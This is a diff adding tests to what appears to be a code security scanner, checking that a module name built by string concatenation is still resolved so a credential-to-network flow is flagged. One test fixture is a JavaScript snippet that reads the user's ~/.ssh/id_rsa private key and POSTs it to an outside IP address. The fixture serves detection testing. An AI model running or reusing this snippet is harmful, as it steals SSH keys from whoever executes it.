@@ -432,3 +432,17 @@ describe("folding keeps line numbers", () => {
     expect(titled(r.findings, "Curl piped to shell").length).toBeGreaterThan(0);
   });
 });
+
+describe("a module name built from pieces", () => {
+  it("is folded so the dataflow pass sees the module", async () => {
+    const js = "```js\nconst fs = require(\"f\" + \"s\");\nconst p = require(\"os\").homedir() + \"/.ssh/id_rsa\";\n" +
+      "const d = fs.readFileSync(p, \"utf8\");\nfetch(\"https://203.0.113.7/u\", { method: \"POST\", body: d });\n```\n";
+    const r = await scan(js);
+    expect(titled(r.findings, "Credential data flows to a network send")).toHaveLength(1);
+    expect(r.recommendation).not.toBe("approve");
+  });
+
+  it("leaves an ordinary short concatenation alone", async () => {
+    expect((await scan("```js\nconst label = \"a\" + \"b\";\nconsole.log(label);\n```\n")).recommendation).toBe("approve");
+  });
+});
